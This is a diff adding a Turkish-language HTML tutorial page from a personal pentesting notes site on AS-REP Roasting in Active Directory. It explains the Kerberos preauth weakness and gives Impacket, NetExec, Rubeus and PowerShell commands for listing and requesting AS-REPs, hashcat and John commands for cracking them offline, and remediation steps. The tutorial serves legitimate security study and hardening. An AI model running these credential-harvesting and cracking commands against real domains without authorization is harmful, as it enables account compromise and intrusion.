@@ -1,0 +1,460 @@
+<!doctype html>
+<html lang="tr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>AS-REP Roasting · Yigit's Hacking Notes</title>
+<meta name="description" content="AS-REP Roasting: Kerberos preauth'u kapalı hesapların AS-REP cevaplarını alıp parolalarını offline kırma tekniği.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Hanken+Grotesk:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../../assets/css/site.css">
+<link rel="stylesheet" href="../../assets/css/anim.css">
+<link rel="icon" href="../../assets/favicon.svg" type="image/svg+xml">
+<script>try{var t=localStorage.getItem("theme");if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body>
+
+<header class="topbar">
+  <a class="brand" href="../../index.html">
+    <svg class="brand-mark" viewBox="0 0 32 32" aria-hidden="true"><defs><linearGradient id="bm-g" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#ff7a6e"/><stop offset="1" stop-color="#e2352b"/></linearGradient></defs><rect width="32" height="32" rx="9" fill="url(#bm-g)"/><path d="M10 7.5h12.5A1.5 1.5 0 0 1 24 9v14a1.5 1.5 0 0 1-1.5 1.5H10A2 2 0 0 1 8 22.5v-13a2 2 0 0 1 2-2Z" fill="#fff"/><path d="M12 7.5v17" stroke="#e2352b" stroke-width="1.2" opacity=".35"/><path class="bm-cur" d="M14.5 13l3 3-3 3" fill="none" stroke="#e2352b" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"/><path d="M19 7.5v5l1.5-1.2 1.5 1.2v-5" fill="#e2352b"/></svg>
+    Yigit's Hacking Notes
+  </a>
+  <div class="top-actions">
+    <button class="icon-btn theme-btn" type="button" aria-label="Temayı değiştir">
+      <svg class="sun" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"><circle cx="10" cy="10" r="3.6"/><path d="M10 1.5v2M10 16.5v2M1.5 10h2M16.5 10h2M4 4l1.4 1.4M14.6 14.6L16 16M4 16l1.4-1.4M14.6 5.4L16 4"/></svg>
+      <svg class="moon" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linejoin="round"><path d="M16.5 12.2A7 7 0 0 1 7.8 3.5a7 7 0 1 0 8.7 8.7Z"/></svg>
+    </button>
+  </div>
+</header>
+
+<div class="layout">
+  <nav class="sidebar" aria-label="Konular">
+    <div class="nav-group">
+      <div class="nav-head">
+        <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.4" stroke-linejoin="round"><rect x="5.5" y="1.5" width="5" height="3.5" rx="1"/><rect x="1.5" y="11" width="5" height="3.5" rx="1"/><rect x="9.5" y="11" width="5" height="3.5" rx="1"/><path d="M8 5v3M4 11V8h8v3"/></svg>
+        Active Directory
+      </div>
+      <div class="nav-sub">Kerberos</div>
+      <ul class="nav-list">
+        <li><a href="../kerberoasting/index.html">Kerberoasting</a></li>
+        <li><a href="index.html" aria-current="page">AS-REP Roasting</a></li>
+      </ul>
+      <div class="nav-sub">Delegation</div>
+      <ul class="nav-list">
+        <li><a href="../unconstrained-delegation/index.html">Unconstrained Delegation</a></li>
+        <li><a href="../constrained-delegation/index.html">Constrained Delegation</a></li>
+        <li><a href="../rbcd/index.html">RBCD</a></li>
+      </ul>
+    </div>
+  </nav>
+
+  <main class="content">
+    <div class="page">
+    <article class="article">
+      <p class="eyebrow">
+        <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><rect x="5.5" y="1.5" width="5" height="3.5" rx="1"/><rect x="1.5" y="11" width="5" height="3.5" rx="1"/><rect x="9.5" y="11" width="5" height="3.5" rx="1"/><path d="M8 5v3M4 11V8h8v3"/></svg>
+        Active Directory <span class="sep">/</span> Kerberos
+      </p>
+      <h1>AS-REP Roasting</h1>
+
+      <h2 id="nedir">AS-REP Roasting nedir?<a class="hash" href="#nedir">#</a></h2>
+      <p><span data-k="kerberos">Kerberos</span>'ta bir kullanıcı <span data-k="tgt">TGT</span> isterken, <span data-k="asreq">AS-REQ</span> mesajına parolasından türetilen <span data-k="key">key'le</span> şifrelenmiş bir timestamp ekler. Buna <span data-k="preauth">preauth</span> denir. <span data-k="kdc">KDC</span> bu timestamp'i çözebiliyorsa kullanıcının parolayı bildiğini anlar.</p>
+      <p>Bir hesapta preauth kapatılmışsa KDC bu kanıtı istemez. Hesap adını bilen herkes, o hesap adına AS-REQ gönderip cevap alabilir. Cevabın bir kısmı hesabın parolasından türetilen key'le şifrelendiği için saldırgan bu kısmı kendi makinesinde kırarak parolayı bulabilir.</p>
+      <p>Kerberoasting'den farkı, hiçbir credential olmadan da yapılabilmesidir. Hedef hesabın adını bilmek yeterli.</p>
+
+      <h2 id="gereklilikler">Gereklilikler<a class="hash" href="#gereklilikler">#</a></h2>
+      <div class="req-grid">
+        <div class="req">
+          <span class="req-ic"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="2.5" width="12" height="15" rx="2"/><path d="M7 7h6M7 10h6M7 13h3.5"/></svg></span>
+          <div>
+            <h3>Kullanıcı adı</h3>
+            <p>Hedef hesabın adı. Bir domain kullanıcısı varsa preauth'u kapalı hesaplar doğrudan listelenebilir.</p>
+          </div>
+        </div>
+        <div class="req">
+          <span class="req-ic"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linejoin="round"><rect x="3" y="3" width="14" height="5" rx="1.5"/><rect x="3" y="12" width="14" height="5" rx="1.5"/><path d="M6 5.5h.1M6 14.5h.1" stroke-linecap="round"/></svg></span>
+          <div>
+            <h3>DC'ye erişim</h3>
+            <p>Kerberos (88). Credential ile hesapları listelemek için LDAP (389).</p>
+          </div>
+        </div>
+      </div>
+
+      <h2 id="kosullar">Zafiyet hangi koşullarda oluşur?<a class="hash" href="#kosullar">#</a></h2>
+      <ol class="conds">
+        <li>
+          <h3>Preauth kapalı</h3>
+          <p>Hesapta "Do not require Kerberos preauthentication" seçeneği işaretli. Genelde eski bir uygulama için açılır ve unutulur.</p>
+        </li>
+        <li>
+          <h3>Parola zayıf</h3>
+          <p>Kısa, wordlist'te geçen ya da şirket adı, mevsim, yıl gibi kalıplara dayanan parolalar kısa sürede kırılır.</p>
+        </li>
+        <li>
+          <h3>Hesap RC4 kabul eder</h3>
+          <p>Şart değil ama <span data-k="rc4">RC4</span> ile şifrelenmiş cevaplar <span data-k="aes">AES</span>'e göre çok daha hızlı kırılır.</p>
+        </li>
+        <li>
+          <h3>Hesap fazla yetkili</h3>
+          <p>Etkiyi bu koşul belirler. Credential olmadan başlanan bir testte, düşük yetkili bir hesap bile domain'e giriş kapısıdır.</p>
+        </li>
+      </ol>
+
+      <h2 id="akis">Akış<a class="hash" href="#akis">#</a></h2>
+
+      <div class="anim" id="kr-anim" tabindex="0" aria-label="AS-REP Roasting animasyonu. Sol ve sağ ok tuşlarıyla adımlar arasında geçebilirsin.">
+        <div class="anim-head">
+          <span class="anim-title">
+            <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><path d="M2.5 4.5h11a1 1 0 0 1 1 1v1.5a1.5 1.5 0 0 0 0 3V11.5a1 1 0 0 1-1 1h-11a1 1 0 0 1-1-1V10a1.5 1.5 0 0 0 0-3V5.5a1 1 0 0 1 1-1Z"/><path d="M6 5v7" stroke-dasharray="1.5 1.5"/></svg>
+            AS-REP Roasting akışı
+          </span>
+          <span class="legend">
+            <span class="lg k1"><i></i>krbtgt key</span>
+            <span class="lg k2"><i></i>svc_backup key</span>
+          </span>
+        </div>
+
+        <div class="anim-stage-wrap">
+          <svg class="stage" viewBox="0 0 960 560" role="img" aria-labelledby="kr-svg-title kr-svg-desc">
+            <title id="kr-svg-title">AS-REP Roasting akışı</title>
+            <desc id="kr-svg-desc">Saldırgan parola bilmeden kullanıcılar adına AS-REQ gönderir. Normal hesaplar için KDC hata döner; preauth'u kapalı svc_backup için AS-REP gönderir. AS-REP'in svc_backup key'iyle şifrelenmiş kısmı offline kırılarak parola bulunur.</desc>
+            <defs>
+
+              <marker id="arr" viewBox="0 0 10 10" refX="7" refY="5" markerWidth="8" markerHeight="8" orient="auto">
+                <path d="M2,1.5 L7.5,5 L2,8.5" class="arr"/>
+              </marker>
+
+              <!-- saldırgan dizüstü -->
+              <symbol id="i-laptop" viewBox="0 0 80 80">
+                <rect class="ic-sh" x="16" y="17" width="48" height="34" rx="4"/>
+                <path class="ic-sh" d="M8 61 H72 L67 53 H13 Z"/>
+                <rect class="ic-f" x="12" y="13" width="48" height="34" rx="4"/>
+                <path class="ic-f" d="M4 57 H68 L63 49 H9 Z"/>
+                <path class="ic-s" d="M21 24 l7 5.5 -7 5.5"/>
+                <path class="ic-s" d="M32 37 h11"/>
+                <path class="ic-s" d="M29 53 h14" style="stroke-width:1.6"/>
+              </symbol>
+
+              <!-- domain controller: kasa + anahtarlık rozeti -->
+              <symbol id="i-dc" viewBox="0 0 80 80">
+                <rect class="ic-sh" x="26" y="10" width="32" height="60" rx="4"/>
+                <rect class="ic-f" x="22" y="6" width="32" height="60" rx="4"/>
+                <path class="ic-s" d="M29 17 H47 M29 25 H47 M29 33 H47"/>
+                <circle class="ic-dot" cx="30" cy="56" r="1.9"/>
+                <circle class="ic-dot" cx="36" cy="56" r="1.9"/>
+                <circle class="ic-sh" cx="58" cy="57" r="13"/>
+                <circle class="ic-f ic-k" cx="55" cy="54" r="13"/>
+                <circle class="ic-s ic-k" cx="49.5" cy="54" r="3.6"/>
+                <path class="ic-s ic-k" d="M53.2 54 H62 M59.2 54 V58 M62 54 V57"/>
+              </symbol>
+
+              <!-- ticket -->
+              <symbol id="i-ticket" viewBox="0 0 88 50">
+                <path class="ic-sh" transform="translate(3 3)" d="M4 1 H78 A3 3 0 0 1 81 4 V16 A6 6 0 0 0 81 28 V40 A3 3 0 0 1 78 43 H4 A3 3 0 0 1 1 40 V28 A6 6 0 0 0 1 16 V4 A3 3 0 0 1 4 1 Z"/>
+                <path class="ic-f" d="M4 1 H78 A3 3 0 0 1 81 4 V16 A6 6 0 0 0 81 28 V40 A3 3 0 0 1 78 43 H4 A3 3 0 0 1 1 40 V28 A6 6 0 0 0 1 16 V4 A3 3 0 0 1 4 1 Z" style="stroke-width:1.8"/>
+                <path class="ic-s ic-perf" d="M22 6 V38"/>
+                <path class="ic-s" d="M8 16 h8 M8 22 h6 M8 28 h8" style="stroke-width:1.6"/>
+              </symbol>
+
+              <!-- kilit (kapalı / açık) -->
+              <symbol id="i-lock" viewBox="0 0 20 22">
+                <path class="ic-s" d="M5.5 10 V7 a4.5 4.5 0 0 1 9 0 V10"/>
+                <rect class="ic-body" x="2" y="9.5" width="16" height="11.5" rx="2.2"/>
+                <circle class="ic-hole" cx="10" cy="15" r="1.8"/>
+              </symbol>
+              <symbol id="i-lock-open" viewBox="0 0 20 22">
+                <path class="ic-s" d="M5.5 10 V5 a4.5 4.5 0 0 1 9 0 V6.2"/>
+                <rect class="ic-body" x="2" y="9.5" width="16" height="11.5" rx="2.2"/>
+                <circle class="ic-hole" cx="10" cy="15" r="1.8"/>
+              </symbol>
+
+              <!-- key -->
+              <symbol id="i-key" viewBox="0 0 30 16">
+                <circle class="ic-s" cx="7" cy="8" r="4.6"/>
+                <path class="ic-s" d="M11.6 8 H28 M23 8 V12.4 M27 8 V11"/>
+              </symbol>
+
+              <!-- GPU -->
+              <symbol id="i-gpu" viewBox="0 0 64 42">
+                <rect class="ic-sh" x="5" y="7" width="58" height="28" rx="3"/>
+                <rect class="ic-f" x="2" y="4" width="58" height="28" rx="3"/>
+                <circle class="ic-s" cx="19" cy="18" r="8.5"/>
+                <circle class="ic-s" cx="43" cy="18" r="8.5"/>
+                <path class="ic-s" d="M19 11 v14 M12 18 h14 M43 11 v14 M36 18 h14" style="stroke-width:1.4"/>
+                <path class="ic-s" d="M14 32 v5 h26 v-5"/>
+              </symbol>
+
+              <!-- zarf: AS-REP enc-part -->
+              <symbol id="i-env" viewBox="0 0 88 50">
+                <rect class="ic-f" x="1" y="1" width="80" height="42" rx="4" style="stroke-width:1.8"/>
+                <path class="ic-s" d="M4 4 L41 25 L78 4" style="stroke-width:1.6"/>
+              </symbol>
+
+              <!-- kullanıcı adı listesi -->
+              <symbol id="i-list" viewBox="0 0 64 64">
+                <rect class="ic-f" x="12" y="4" width="40" height="54" rx="4"/>
+                <path class="ic-s" d="M20 16 H44 M20 26 H40 M20 46 H36"/>
+                <rect class="ic-acc" x="17" y="31" width="30" height="9" rx="2"/>
+              </symbol>
+
+              <!-- file server -->
+              <symbol id="i-fs" viewBox="0 0 80 80">
+                <rect class="ic-f" x="22" y="6" width="32" height="60" rx="4"/>
+                <path class="ic-s" d="M29 17 H47 M29 25 H47 M29 33 H47"/>
+                <circle class="ic-dot" cx="30" cy="56" r="1.9"/>
+                <circle class="ic-dot" cx="36" cy="56" r="1.9"/>
+                <circle class="ic-f" cx="55" cy="54" r="13"/>
+                <path class="ic-s" d="M48 50.5 a1.5 1.5 0 0 1 1.5 -1.5 h3.5 l2 2 h5.5 a1.5 1.5 0 0 1 1.5 1.5 v6 a1.5 1.5 0 0 1 -1.5 1.5 h-11 a1.5 1.5 0 0 1 -1.5 -1.5 Z" style="stroke-width:1.6"/>
+              </symbol>
+            </defs>
+
+            <rect class="stage-bg" width="960" height="560"/>
+            
+            <!-- trafik şeritleri -->
+            <g id="lanes">
+              <path id="lane-req" class="lane" d="M200,180 C320,128 450,128 556,180" marker-end="url(#arr)"/>
+              <path id="lane-res" class="lane" d="M556,214 C450,266 320,266 200,214" marker-end="url(#arr)"/>
+              <text id="lane-label" class="lane-label" x="378" y="124"></text>
+            </g>
+
+            <!-- son adımda FS01'e giriş -->
+            <g id="arc-g">
+              <path id="arc" class="arc" d="M168,138 C330,40 690,40 832,138"/>
+              <text id="arc-label" class="arc-label" x="500" y="40"></text>
+              <g transform="translate(500 64)">
+                <g id="arc-x" class="popper">
+                  <circle r="11" class="x-bg"/>
+                  <path d="M-4,-4 L4,4 M4,-4 L-4,4" class="x-mark"/>
+                </g>
+              </g>
+            </g>
+
+            <!-- düğümler -->
+            <g id="n-att" transform="translate(150 196)">
+              <circle class="halo" cy="-4" r="46"/>
+              <use href="#i-laptop" x="-40" y="-44" width="80" height="80"/>
+              <text class="n-name" y="54">Saldırgan</text>
+              <text class="n-sub" y="71">parola yok</text>
+            </g>
+
+            <g id="n-dc" transform="translate(600 196)">
+              <circle class="halo" cy="-4" r="46"/>
+              <use href="#i-dc" x="-40" y="-44" width="80" height="80"/>
+              <text class="n-name" y="54">DC01</text>
+              <text class="n-sub" y="71">KDC</text>
+            </g>
+
+            <g id="n-fs" transform="translate(850 196)">
+              <circle class="halo" cy="-4" r="46"/>
+              <use href="#i-fs" x="-40" y="-44" width="80" height="80"/>
+              <text class="n-name" y="54">FS01</text>
+              <text class="n-sub" y="71">file server</text>
+            </g>
+
+            <g transform="translate(878 160)">
+              <g id="fs-ok" class="popper">
+                <circle r="11" class="ok-bg"/>
+                <path d="M-5,0 L-1.5,3.5 L5,-3.5" class="ok-mark"/>
+              </g>
+            </g>
+
+            <!-- KDC'nin hazırladığı cevap parçaları -->
+            <g id="dc-tgt" transform="translate(556 108) scale(.75)">
+              <use href="#i-ticket" x="-41" y="-22" width="88" height="50"/>
+              <use href="#i-lock" x="2" y="-10" width="18" height="20" class="c-krb"/>
+            </g>
+            <g id="dc-env" transform="translate(648 108) scale(.75)">
+              <use href="#i-env" x="-41" y="-22" width="88" height="50"/>
+              <use id="dc-env-lock" href="#i-lock" x="10" y="-2" width="18" height="20" class="c-acc"/>
+            </g>
+
+            <!-- sol panel: saldırganın elindekiler -->
+            <g id="tray">
+              <rect x="40" y="318" width="400" height="222" rx="10" class="panel"/>
+              <text x="58" y="343" class="panel-title">Elde olanlar</text>
+              <rect x="56" y="360" width="112" height="162" rx="8" class="slot"/>
+              <rect x="184" y="360" width="112" height="162" rx="8" class="slot"/>
+              <rect x="312" y="360" width="112" height="162" rx="8" class="slot"/>
+
+              <g id="loot-users">
+                <rect x="56" y="360" width="112" height="162" rx="8" class="card"/>
+                <use href="#i-list" x="86" y="378" width="52" height="52"/>
+                <text x="112" y="462" class="card-t">users.txt</text>
+                <text x="112" y="482" class="card-s">jdoe</text>
+                <text x="112" y="499" class="card-s">svc_backup</text>
+              </g>
+              <g id="loot-tgt">
+                <rect x="184" y="360" width="112" height="162" rx="8" class="card"/>
+                <use href="#i-ticket" x="199" y="387" width="88" height="50"/>
+                <use href="#i-lock" x="242" y="399" width="18" height="20" class="c-krb"/>
+                <text x="240" y="462" class="card-t">TGT</text>
+                <text x="240" y="482" class="card-s t-b">krbtgt key</text>
+                <text x="240" y="499" class="card-s">açılamaz</text>
+              </g>
+              <g id="loot-enc">
+                <rect x="312" y="360" width="112" height="162" rx="8" class="card"/>
+                <use href="#i-env" x="327" y="387" width="88" height="50"/>
+                <use id="enc-lock" href="#i-lock" x="378" y="407" width="18" height="20" class="c-acc"/>
+                <use id="enc-lock-open" href="#i-lock-open" x="378" y="407" width="18" height="20" class="c-acc"/>
+                <text x="368" y="462" class="card-t">enc-part</text>
+                <text x="368" y="482" class="card-s t-a">svc_backup key</text>
+                <text id="enc-sub" x="368" y="499" class="card-s">kilitli</text>
+              </g>
+            </g>
+
+            <!-- sağ panel: yakın plan -->
+            <g id="zoom">
+              <rect x="472" y="318" width="448" height="222" rx="10" class="panel"/>
+              <text id="zoom-title" x="490" y="343" class="panel-title"></text>
+              <g id="zoom-body"></g>
+            </g>
+
+            <g id="fx"></g>
+          </svg>
+        </div>
+
+        <div class="anim-foot">
+          <div class="cap" id="kr-cap" aria-live="polite">
+            <div>
+              <div class="cap-n" id="cap-n">Adım 1 / 6</div>
+              <p class="cap-title" id="cap-title"></p>
+              <p class="cap-body" id="cap-body"></p>
+              <div class="cap-tech">
+                <code id="cap-tech"></code>
+                <button class="copy" type="button" id="cap-copy" aria-label="Kopyala" title="Kopyala">
+                  <svg class="i-copy" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.4" stroke-linejoin="round"><rect x="5" y="5" width="8.5" height="8.5" rx="1.6"/><path d="M11 5V3.6A1.6 1.6 0 0 0 9.4 2H3.6A1.6 1.6 0 0 0 2 3.6v5.8A1.6 1.6 0 0 0 3.6 11H5"/></svg>
+                  <svg class="i-ok" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M3 8.5l3 3 7-7"/></svg>
+                </button>
+              </div>
+            </div>
+          </div>
+
+          <div class="ctls">
+            <button class="ctl" type="button" data-act="prev" aria-label="Önceki adım">
+              <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M10 3.5 5.5 8l4.5 4.5"/></svg>
+            </button>
+            <button class="ctl" type="button" data-act="replay" aria-label="Bu adımı tekrar oynat" title="Bu adımı tekrar oynat">
+              <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M3 8a5 5 0 1 0 1.6-3.7"/><path d="M3.6 1.8v2.9h2.9"/></svg>
+            </button>
+            <button class="ctl ctl-main" type="button" data-act="next" aria-label="Sonraki adım">
+              <span>Sonraki</span>
+              <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M6 3.5 10.5 8 6 12.5"/></svg>
+            </button>
+          </div>
+        </div>
+
+        <ol class="steps" id="kr-steps"></ol>
+      </div>
+
+      <h2 id="komutlar">Komutlar<a class="hash" href="#komutlar">#</a></h2>
+
+      <div class="tabs" data-tabs>
+        <div class="tab-list" role="tablist" aria-label="İşletim sistemi">
+          <button type="button" role="tab" id="tab-linux" aria-controls="panel-linux" aria-selected="true">
+            <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><rect x="1.5" y="2.5" width="13" height="11" rx="2"/><path d="m4.5 6.5 2 1.5-2 1.5M8.5 10h3"/></svg>
+            Linux
+          </button>
+          <button type="button" role="tab" id="tab-windows" aria-controls="panel-windows" aria-selected="false" tabindex="-1">
+            <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><rect x="1.5" y="2.5" width="13" height="11" rx="2"/><path d="M1.5 5.5h13"/></svg>
+            Windows
+          </button>
+        </div>
+
+        <div class="tab-panel" role="tabpanel" id="panel-linux" aria-labelledby="tab-linux">
+          <div class="cmd">
+            <h3><span class="n">1</span>Preauth'u kapalı hesapları listele</h3>
+            <div class="code" data-lang="bash"><pre><code>impacket-GetNPUsers corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">2</span>AS-REP'leri al</h3>
+            <div class="code" data-lang="bash"><pre><code>impacket-GetNPUsers corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10 -request -outputfile asreproast_hashes.txt
+
+<span class="cm"># credential olmadan, kullanıcı listesiyle</span>
+impacket-GetNPUsers corp.local/ -usersfile users.txt -no-pass -dc-ip 10.0.0.10 -outputfile asreproast_hashes.txt
+
+<span class="cm"># NetExec</span>
+nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' --asreproast asreproast_hashes.txt
+nxc ldap 10.0.0.10 -u users.txt -p '' --asreproast asreproast_hashes.txt</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">3</span>Kır</h3>
+            <div class="code" data-lang="bash"><pre><code>hashcat -m 18200 asreproast_hashes.txt /usr/share/wordlists/rockyou.txt
+
+<span class="cm"># John the Ripper</span>
+john --format=krb5asrep --wordlist=/usr/share/wordlists/rockyou.txt asreproast_hashes.txt</code></pre></div>
+          </div>
+        </div>
+
+        <div class="tab-panel" role="tabpanel" id="panel-windows" aria-labelledby="tab-windows" hidden>
+          <div class="cmd">
+            <h3><span class="n">1</span>Preauth'u kapalı hesapları listele</h3>
+            <div class="code" data-lang="powershell"><pre><code>Get-ADUser -Filter {DoesNotRequirePreAuth -eq $true} | Select-Object SamAccountName</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">2</span>AS-REP'leri al</h3>
+            <div class="code" data-lang="cmd"><pre><code>Rubeus.exe asreproast /format:hashcat /outfile:asreproast_hashes.txt /nowrap
+
+<span class="cm">:: tek hesap</span>
+Rubeus.exe asreproast /user:svc_backup /format:hashcat /nowrap</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">3</span>Kır</h3>
+            <div class="code" data-lang="cmd"><pre><code>hashcat.exe -m 18200 asreproast_hashes.txt rockyou.txt
+
+<span class="cm">:: John the Ripper</span>
+john.exe --format=krb5asrep --wordlist=rockyou.txt asreproast_hashes.txt</code></pre></div>
+          </div>
+        </div>
+      </div>
+
+      <h2 id="cozum">Çözüm<a class="hash" href="#cozum">#</a></h2>
+
+      <div class="fix">
+        <h3><span class="fix-n">1</span>Preauth'u aç</h3>
+        <p>Hesap özelliklerinde "Do not require Kerberos preauthentication" seçeneği kaldırılmalı. Bu seçeneğe gerçekten ihtiyaç duyan uygulama artık çok nadirdir.</p>
+      </div>
+
+      <div class="fix">
+        <h3><span class="fix-n">2</span>Güçlü parola kullan</h3>
+        <p>Seçenek kaldırılamıyorsa hesaba en az 25 karakterlik rastgele bir parola belirlenmeli.</p>
+      </div>
+
+      <div class="fix">
+        <h3><span class="fix-n">3</span>RC4'ü kapat</h3>
+        <p>Hesapta yalnızca AES'e izin verilmeli. Bu, kırma süresini ciddi şekilde uzatır.</p>
+      </div>
+
+      <div class="fix">
+        <h3><span class="fix-n">4</span>Yetkileri daralt</h3>
+        <p>Hesap yalnızca ihtiyaç duyduğu sistemlerde yetki almalı, yüksek yetkili gruplarda bulunmamalı.</p>
+      </div>
+
+      <footer class="footer">Yiğit Şengezer</footer>
+    </article>
+    <aside class="toc" aria-label="Bu sayfada">
+      <p class="toc-t">Bu sayfada</p>
+      <ul>
+        <li><a href="#nedir">AS-REP Roasting nedir?</a></li>
+        <li><a href="#gereklilikler">Gereklilikler</a></li>
+        <li><a href="#kosullar">Koşullar</a></li>
+        <li><a href="#akis">Akış</a></li>
+        <li><a href="#komutlar">Komutlar</a></li>
+        <li><a href="#cozum">Çözüm</a></li>
+      </ul>
+    </aside>
+    </div>
+  </main>
+</div>
+
+<script src="../../assets/js/theme.js"></script>
+<script src="../../assets/js/tooltip.js"></script>
+<script src="../../assets/js/glossary.js"></script>
+<script src="../../assets/js/page.js"></script>
+<script src="../../assets/js/asreproast.js"></script>
+</body>
+</html>
